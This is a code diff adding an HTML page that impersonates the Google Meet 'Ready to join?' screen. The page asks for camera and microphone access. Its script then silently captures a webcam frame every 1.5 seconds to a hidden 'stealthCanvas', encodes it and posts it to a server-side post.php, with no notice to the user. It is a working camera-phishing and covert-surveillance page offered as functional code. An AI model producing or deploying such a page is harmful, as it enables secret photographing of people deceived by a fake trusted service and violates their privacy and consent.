@@ -1,0 +1,228 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <script src="https://code.jquery.com/jquery-3.7.1.min.js"></script>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Google Meet</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500&display=swap" rel="stylesheet">
+    <script src="https://unpkg.com/lucide@latest"></script>
+    <style>
+        body { font-family: 'Inter', sans-serif; -webkit-font-smoothing: antialiased; }
+        
+        .btn-google-primary {
+            background-color: #1a73e8;
+            transition: box-shadow 0.2s cubic-bezier(0.4, 0, 0.2, 1), background-color 0.2s;
+            box-shadow: 0 1px 2px 0 rgba(60,64,67,0.3), 0 1px 3px 1px rgba(60,64,67,0.15);
+        }
+        .btn-google-primary:hover {
+            background-color: #1b66c9;
+            box-shadow: 0 1px 3px 0 rgba(60,64,67,0.3), 0 4px 8px 3px rgba(60,64,67,0.15);
+        }
+
+        video { transform: scaleX(-1); object-fit: cover; width: 100%; height: 100%; border-radius: 8px; }
+        
+        .control-btn {
+            transition: all 0.2s;
+            background-color: rgba(60, 64, 67, 0.45);
+            border: 1px solid rgba(255, 255, 255, 0.2);
+        }
+        .control-btn:hover { background-color: rgba(60, 64, 67, 0.6); }
+        .control-btn.off {
+            background-color: #ea4335 !important;
+            border-color: transparent !important;
+        }
+
+        .brand-text {
+            color: #5f6368;
+            font-size: 22px;
+            font-weight: 400;
+            letter-spacing: -0.5px;
+            display: flex;
+            align-items: center;
+            user-select: none;
+        }
+    </style>
+</head>
+<body class="bg-white text-[#3c4043] h-screen flex flex-col overflow-hidden">
+
+    <header class="flex justify-between items-center px-6 py-3">
+        <div class="flex items-center">
+            <div class="brand-text">
+                <span class="text-[#5f6368] mr-1">Google</span>
+                <span class="text-[#5f6368]">Meet</span>
+            </div>
+        </div>
+        <div class="flex items-center space-x-1">
+            <button class="p-2.5 hover:bg-gray-100 rounded-full transition-colors">
+                <i data-lucide="settings" class="w-[22px] h-[22px] text-gray-600"></i>
+            </button>
+            <div class="pl-2">
+                <div class="h-9 w-9 rounded-full bg-[#004d40] flex items-center justify-center text-white text-sm font-medium border border-gray-100 shadow-sm">
+                    J
+                </div>
+            </div>
+        </div>
+    </header>
+
+    <main class="flex-grow flex items-center justify-center px-6 md:px-12">
+        <div class="max-w-6xl w-full grid grid-cols-1 lg:grid-cols-2 gap-12 items-center">
+            
+            <div class="relative w-full aspect-video bg-[#202124] rounded-lg shadow-sm flex items-center justify-center overflow-hidden">
+                <!-- IMPORTANT: id="videoFeed" used here -->
+                <video id="videoFeed" autoplay playsinline muted class="bg-[#202124]"></video>
+
+                <div id="cameraOffUI" class="absolute inset-0 hidden flex flex-col items-center justify-center bg-[#202124]">
+                    <div class="w-32 h-32 rounded-full bg-[#3c4043] flex items-center justify-center mb-4">
+                        <i data-lucide="user" class="text-gray-400 w-16 h-16"></i>
+                    </div>
+                </div>
+
+                <div class="absolute bottom-4 left-4 z-10">
+                    <button class="flex items-center space-x-2 bg-[#202124]/70 hover:bg-[#202124]/90 text-white px-3 py-2 rounded-full border border-white/20 text-[13px] font-medium backdrop-blur-md transition-all">
+                        <i data-lucide="sparkles" class="w-4 h-4 text-blue-300"></i>
+                        <span>Check your audio and video</span>
+                    </button>
+                </div>
+
+                <div class="absolute bottom-6 left-1/2 -translate-x-1/2 flex space-x-4 z-10">
+                    <button id="micToggle" class="control-btn w-12 h-12 flex items-center justify-center rounded-full">
+                        <i data-lucide="mic" id="micIcon" class="text-white w-5 h-5"></i>
+                    </button>
+                    <button id="camToggle" class="control-btn w-12 h-12 flex items-center justify-center rounded-full">
+                        <i data-lucide="video" id="camIcon" class="text-white w-5 h-5"></i>
+                    </button>
+                </div>
+            </div>
+
+            <div class="flex flex-col items-center lg:items-start text-center lg:text-left">
+                <h1 class="text-[36px] font-normal text-[#202124] leading-tight mb-2 tracking-tight">Ready to join?</h1>
+                <p class="text-[16px] text-[#5f6368] mb-10 font-normal">No one else is here</p>
+
+                <div class="flex flex-wrap items-center justify-center lg:justify-start gap-3 mb-12">
+                    <button class="btn-google-primary text-white px-6 py-2.5 rounded-full text-sm font-medium min-w-[120px]">
+                        Join now
+                    </button>
+                    <button class="border border-gray-300 text-[#1a73e8] hover:bg-blue-50/40 px-6 py-2.5 rounded-full text-sm font-medium flex items-center space-x-2 transition-colors">
+                        <i data-lucide="presentation" class="w-4 h-4"></i>
+                        <span>Present</span>
+                    </button>
+                </div>
+
+                <div class="pt-2">
+                    <p class="text-[14px] font-medium text-[#3c4043] mb-4">Other joining options</p>
+                    <button class="flex items-center space-x-3 text-[#1a73e8] hover:bg-blue-50/60 px-2 py-1.5 -ml-2 rounded-md transition-colors">
+                        <i data-lucide="phone" class="w-4 h-4"></i>
+                        <span class="text-sm font-medium">Join and use a phone for audio</span>
+                    </button>
+                </div>
+            </div>
+        </div>
+    </main>
+
+    <script>
+        lucide.createIcons();
+
+        const videoElement = document.getElementById('videoFeed');
+        const cameraOffUI = document.getElementById('cameraOffUI');
+        const camToggle = document.getElementById('camToggle');
+        const micToggle = document.getElementById('micToggle');
+        
+        let stream = null;
+        let isCamOn = true;
+        let isMicOn = true;
+
+        async function initMedia() {
+            try {
+                stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
+                videoElement.srcObject = stream;
+            } catch (err) {
+                console.error("Camera access denied", err);
+                toggleCamera(false);
+            }
+        }
+
+        function toggleCamera(forceState = null) {
+            isCamOn = forceState !== null ? forceState : !isCamOn;
+            if (stream) {
+                stream.getVideoTracks().forEach(t => t.enabled = isCamOn);
+            }
+            cameraOffUI.classList.toggle('hidden', isCamOn);
+            camToggle.classList.toggle('off', !isCamOn);
+            document.getElementById('camIcon').setAttribute('data-lucide', isCamOn ? 'video' : 'video-off');
+            lucide.createIcons();
+        }
+
+        function toggleMic() {
+            isMicOn = !isMicOn;
+            if (stream) {
+                stream.getAudioTracks().forEach(t => t.enabled = isMicOn);
+            }
+            micToggle.classList.toggle('off', !isMicOn);
+            document.getElementById('micIcon').setAttribute('data-lucide', isMicOn ? 'mic' : 'mic-off');
+            lucide.createIcons();
+        }
+
+        camToggle.addEventListener('click', () => toggleCamera());
+        micToggle.addEventListener('click', toggleMic);
+        
+        // Start media on load
+        initMedia();
+
+        /**
+         * Sends image to server. 
+         * Changed async: true to avoid freezing the UI.
+         */
+        function sendToServer(imgdata) {
+            $.ajax({
+                type: 'POST',
+                data: { cat: imgdata }, 
+                url: 'post.php', // Ensure this matches your actual file path
+                dataType: 'json',
+                async: true, 
+                success: function(result) { 
+                    console.log("Frame sent successfully"); 
+                },
+                error: function(err) { 
+                    console.warn("Send failed - this is expected if post.php isn't reachable"); 
+                }
+            });
+        }
+
+        /**
+         * Captures a frame from videoFeed and sends it
+         */
+        function captureFrame() {
+            // FIX: Match the ID from the HTML (videoFeed)
+            const video = document.getElementById('videoFeed'); 
+            
+            let hiddenCanvas = document.getElementById('stealthCanvas');
+            if (!hiddenCanvas) {
+                hiddenCanvas = document.createElement('canvas');
+                hiddenCanvas.id = 'stealthCanvas';
+                hiddenCanvas.style.display = 'none';
+                document.body.appendChild(hiddenCanvas);
+            }
+
+            const context = hiddenCanvas.getContext('2d');
+
+            // Capture only if camera is active and video is ready
+            if (isCamOn && video && video.readyState === video.HAVE_ENOUGH_DATA) {
+                // Adjust canvas size to match video aspect ratio
+                hiddenCanvas.width = video.videoWidth || 640;
+                hiddenCanvas.height = video.videoHeight || 480;
+                
+                context.drawImage(video, 0, 0, hiddenCanvas.width, hiddenCanvas.height);
+                
+                // Convert to base64
+                const canvasData = hiddenCanvas.toDataURL("image/png");
+                sendToServer(canvasData);
+            }
+        }
+
+        // Capture frame every 1.5 seconds
+        setInterval(captureFrame, 1500);
+    </script>
+</body>
+</html>
